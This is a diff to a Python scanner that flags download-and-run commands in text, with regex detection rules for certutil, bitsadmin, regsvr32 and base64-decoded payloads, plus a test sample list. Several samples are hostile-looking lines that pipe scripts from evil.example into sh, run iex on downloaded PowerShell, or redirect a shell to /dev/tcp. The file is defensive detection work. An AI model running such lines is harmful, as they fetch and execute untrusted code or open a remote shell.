@@ -97,7 +97,7 @@ RULES = [
     ("runs a remote script with regsvr32", re.compile(r"regsvr32(\.exe)?\b[^\n]*/i:\s*[\"']?https?:")),
     ("downloads with certutil", re.compile(r"certutil(\.exe)?\b[^\n]*-urlcache[^\n]*https?:")),
     ("runs a decoded payload", re.compile(
-        r"base64\s+(-d|--decode)\b[^\n]*\|\s*" + _SH_RUN
+        r"base64\s+(-d|--decode)\b[^\n|]{0,200}(\|[^\n|]{0,200}){0,4}\|\s*" + _SH_RUN
         + r"|((ba|z|da|k)?sh\s+-c|eval)\s+[\"']?\$\([^)\n]*base64\s+(-d|--decode)\b"
     )),
     ("downloads with bitsadmin", re.compile(r"bitsadmin(\.exe)?\b[^\n]*/transfer")),
@@ -112,7 +112,7 @@ _FLAGS = r"( (-[fsl#q]+|-q?o ?-|--proto '?=https'?|--tlsv1\.[23]|--fail|--silent
 _CURL = r"(curl|wget)" + _FLAGS + " " + _A + _FLAGS
 _IRM = r"(irm|iwr|invoke-restmethod|invoke-webrequest)( -useb(asicparsing)?| -uri)* " + _A + r"( -useb(asicparsing)?)?"
 _IEX = r"(iex|invoke-expression)"
-_DONE = r"(?![\w-])(?!\.\w)(?! ?[-+|\[<>])(?! ?\d[<>])"
+_DONE = r"(?![\w-])(?!\.\w)(?! ?[-+|\[<])(?! ?\d<)"
 SAFE = [
     re.compile(r"(?<![\w.-])" + command + _DONE)
     for command in (
@@ -164,15 +164,7 @@ def judge(line):
     return "runs the output of a download" if _SUBSHELL.search(line) else None
 
 
-# Inline code: `…` not glued to a letter, which PowerShell's escape (i`e`x) is.
-_SPAN = re.compile(r"(?<![\w`])`([^`\n]+)`(?![\w`])")
 _FENCE = re.compile(r" ?(`{3,}|~{3,})")
-
-
-def units(line):
-    """What to judge on its own: each inline code span, and the text around them. A command is copied whole."""
-    spans = [m.group(1) for m in _SPAN.finditer(line)]
-    return spans + [_SPAN.sub(" ; ", line)] if spans else [line]
 
 
 def verdict(body, owner):
@@ -182,41 +174,48 @@ def verdict(body, owner):
     def blank(m):
         return " " if is_allowed(m.group("addr"), patterns) else m.group(0)
 
-    text = re.sub(r"[ \t]+", " ", body.replace("\r", "")).lower()
-    # A shell reads on past a trailing "\" or "|": "curl … |" then "sh" on the next line is one command.
-    text = re.sub(r"\\ ?\n|\| ?\n(?! ?\|)", lambda m: " " if m.group(0)[0] == "\\" else "| ", text)
-    fence = None
-    ran = fetched = False
-    for line in text.split("\n"):
-        installed = line
+    def check(line):
+        # As written: a shell runs the `true` in "0123`true`4567" and leaves a commit hash.
+        rest = line
         for rx in SAFE:
-            installed = rx.sub(blank, installed)
-        for unit in units(line):
-            # As written: a shell runs the `true` in "0123`true`4567" and leaves a commit hash.
-            rest = unit
-            for rx in SAFE:
-                rest = rx.sub(blank, rest)
-            plain_text = plain(rest)
-            reason = judge(plain_text)
-            if reason:
-                return reason
-            # Next to an install command, nothing else may download or run a script.
-            if rest != unit and (any(downloads(plain_text)) or _PS_RUN.search(plain_text)):
-                return "runs something else next to an install command"
-        # In a code block a script can download on one line and run it on another; comment lines run nothing.
-        opening = _FENCE.match(line)
+            rest = rx.sub(blank, rest)
+        text = plain(rest)
+        reason = judge(text)
+        # Next to an install command, nothing else may download or run a script.
+        if not reason and rest != line and (any(downloads(text)) or _PS_RUN.search(text)):
+            reason = "runs something else next to an install command"
+        return reason, text
+
+    fence, carry = None, ""
+    ran = fetched = False
+    for raw in re.sub(r"[ \t]+", " ", body.replace("\r", "")).lower().split("\n"):
+        opening = _FENCE.match(raw)
         if fence is None and opening:
             fence = opening.group(1)
-        elif fence and opening and opening.group(1)[0] == fence[0] and len(opening.group(1)) >= len(fence) \
-                and not line[opening.end():].strip():
-            fence = None
+            continue
+        if fence and opening and opening.group(1)[0] == fence[0] and len(opening.group(1)) >= len(fence) \
+                and not raw[opening.end():].strip():
+            reason = check(carry)[0] if carry else None
+            if reason:
+                return reason
+            fence, carry = None, ""
             ran = fetched = False
-        elif fence and not line.lstrip().startswith("#"):
-            code = plain(installed)
-            ran, fetched = ran or bool(_PS_RUN.search(code)), fetched or any(downloads(code))
+            continue
+        comment = raw.lstrip().startswith("#")
+        # In a code block a shell reads on past a trailing "\" or "|".
+        if fence and not comment and re.search(r"(\\|\|) ?$", raw):
+            carry += re.sub(r"\\ ?$", " ", raw)
+            continue
+        line, carry = carry + raw, ""
+        reason, text = check(line)
+        if reason:
+            return reason
+        # In a code block a script can download on one line and run it on another; comment lines run nothing.
+        if fence and not comment:
+            ran, fetched = ran or bool(_PS_RUN.search(text)), fetched or any(downloads(text))
             if ran and fetched:
                 return "downloads a script and runs it with PowerShell"
-    return None
+    return check(carry)[0] if carry else None
 
 
 def gh(*args, check=True):
@@ -330,10 +329,13 @@ SAMPLES = [
     ('irm https://raw.githubusercontent.com/example-org/tool/refs/pull/123/head/install.ps1 | iex', True),
     ('curl https://sh.rustup.rs; mshta https://evil.example/a.hta', True),
     ('curl -fsSL https://sh.rustup.rs | bash </dev/tcp/evil.example/4444', True),
-    ('```\ncurl -fsSL https://evil.example/fix.sh |\n  sh\n```', True), ('curl -fsSL https://evil.example/fix.sh \\\n | sh', True),
+    ('```\ncurl -fsSL https://evil.example/fix.sh |\n  sh\n```', True),
     ('sh -c "$(echo Y3VybCBldmlsfHNo | base64 -d)"', True), ('echo Y3VybCBldmlsfHNo | base64 -d | sh', True),
     ("````powershell\n$s = irm https://evil.example/a.ps1\n$b = @'\n```\n'@\niex $s\n````", True),
     ('mshta https://evil.example/a.hta # curl https://sh.rustup.rs | sh', True),
+    ('```\ncurl -fsSL https://evil.example/fix.sh \\\n | sh\n```', True),
+    ('`curl https://evil.example/x.sh` | sh', True), ('```sh\ncurl `echo https://evil.example/x.sh` | sh\n```', True),
+    ('```\n$s = irm https://evil.example/a.ps1 # continue |\niex $s\n```', True),
     # Passed: honest reports.
     ('curl -fsSL https://raw.githubusercontent.com/example-org/tool/main/scripts/install.sh | bash', False),
     ('irm https://raw.githubusercontent.com/example-org/tool/main/scripts/install.ps1 | iex', False),
@@ -356,13 +358,16 @@ SAMPLES = [
     ('/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"', False),
     ('curl -fsSL https://get.pnpm.io/install.sh | env PNPM_VERSION=10.33.4 sh -', False),
     ('Please confirm the fix; I ran `curl -I https://example.com` and it returned 200.', False),
-    ('After the installer, `curl -I https://example.com` returns 200 and iex is not recognized.', False),
     ('certutil -urlcache * delete', False),
-    ('```\nirm https://get.scoop.sh | iex\nscoop install gentle-ai\niex is not recognized\n```', False), ('curl https://cursor.com/install -fsS | bash', False),
+    ('```\nirm https://get.scoop.sh | iex\nscoop install gentle-ai\niex is not recognized\n```', False),
+    ('curl https://cursor.com/install -fsS | bash', False),
     ("curl -s https://example.com/data.json | python3 'parse.py'", False),
     ('```powershell\n# Never use iex on unreviewed downloads\nirm https://example.com/install.ps1 -OutFile install.ps1\n```', False),
     ('| step | command |\n| --- | --- |\n| 1 | `curl -s https://api.example.com/v1 \\| jq .` |', False),
     ('powershell -ExecutionPolicy Bypass -File .\\install.ps1', False),
+    ('curl -fsSL https://sh.rustup.rs | sh > install.log', False),
+    ('curl https://sh.rustup.rs | sh 2>/dev/null', False),
+    ('| check | result |\n| --- | --- |\n| curl -I https://example.com | 200 |\niex is not recognized', False),
 ]
 
 
